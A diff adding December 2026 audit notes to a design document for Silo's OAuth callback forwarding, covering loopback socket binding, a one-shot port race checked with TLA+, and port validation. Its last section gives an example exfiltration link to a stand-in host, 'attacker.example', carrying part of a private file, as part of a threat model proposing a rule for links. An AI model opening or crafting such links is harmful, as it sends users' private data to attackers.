@@ -84,3 +84,50 @@ So the two crossings of the notes are known before they happen: Silo gets the li
 on your Mac, only until that one answer comes, then passes it to the same port in the computer.
 Two computers that pick the same port at once is the case left: Silo can refuse the second until
 the first is done. The scripts are in the project files, `research/2026-11-24-mcp-oauth`.
+
+## Audit notes (December 2026)
+
+An agent's part, 2 December 2026. Two TLA+ trials of the link and its callback port, and probes on
+polarzero's Mac, found what follows (`research/2026-12-01-boundary-secrets-links-tla-and-audit`,
+`research/2026-12-01-boundary-oauth-tla-counter-audit`,
+`research/2026-12-01-macos-security-and-apfs-live-probes`,
+`research/2026-12-01-sys-simsys-driver-wave4-audit`, `research/2026-12-01-plan-and-threat-model-audit`).
+The reports are on their audit branches, not yet on `main`.
+
+**The listener on your Mac.**
+
+- For a `localhost` redirect, the helper binds both `127.0.0.1:P` and `[::1]:P`, with `IPV6_V6ONLY`
+  set to 1 and `SO_REUSEADDR` set to 1, and never `SO_REUSEPORT`. If either bind fails, it releases
+  the other and the open fails. A `127.0.0.1` or `[::1]` redirect binds that address only. Measured:
+  with this, none of 40 attempts by another program received a callback. With `SO_REUSEPORT` on
+  Silo's sockets, a later bind took 9 callbacks of 9. Without `SO_REUSEADDR`, binding the same port
+  again right after a callback failed (`TIME_WAIT`). Case without the second address: another
+  program binds `[::1]:P`, the browser tries `::1` first, and that program gets the code.
+- A failed open ends the sign-in before the redirect reaches the browser. In the one run where
+  Silo's open failed and the flow went on, the other program received every callback.
+- A link is resolved only once its port is open. Until then a failed open is tried again until the
+  link's time limit, and the browser is opened only on `opened`. Today an open that fails, even
+  against your own `codex login`, ends the sign-in for good, and a resent open can then bind the
+  port with no row in the engine.
+
+**The one-shot port.** As built and as `mvp-api-v2` words it, the browser may reach the port before
+Silo holds it, a favicon or a prefetch takes the one forward, and "then closes" hands the port, and
+the browser's retry with the same code, to the next program that binds it. The port is opened first,
+then the link in your browser. It forwards the one request to the `redirect_uri` path that carries
+the link's `state`, never records its query, answers every other request without forwarding it, and
+closes at its time limit or when the computer stops. Taking it is atomic: with the check and the
+mark apart, the browser's callback and its retry both reach the computer (TLC, 10 states).
+
+**The port is read from the link.** The engine reads the port from the link's `redirect_uri` and
+refuses one that is not loopback or is under 1024. Today it takes `callback_port` from what the
+computer says, and any port above 0 passes. A flood of links fills the driver's queue of 64
+observations, so a `port_finished` can be refused and its port stays open in the state: an
+observation that changes the state gets a place kept for it, one per port.
+
+**A restore ends sign-ins** (`restore-to-a-checkpoint`'s audit notes).
+
+**A rule for links** is still missing. A closed computer can ask to open
+`http://192.168.1.1/apply.cgi?…`, or `https://attacker.example/cb?d=<1 KB of a private file>`, and
+your yes makes your browser send it. The threat model proposes: a link is the eighth channel of
+`channel-list`; only `https` to a public host; the ask shows the host and the decoded query, with
+its length; a closed computer opens no link. polarzero's to rule.
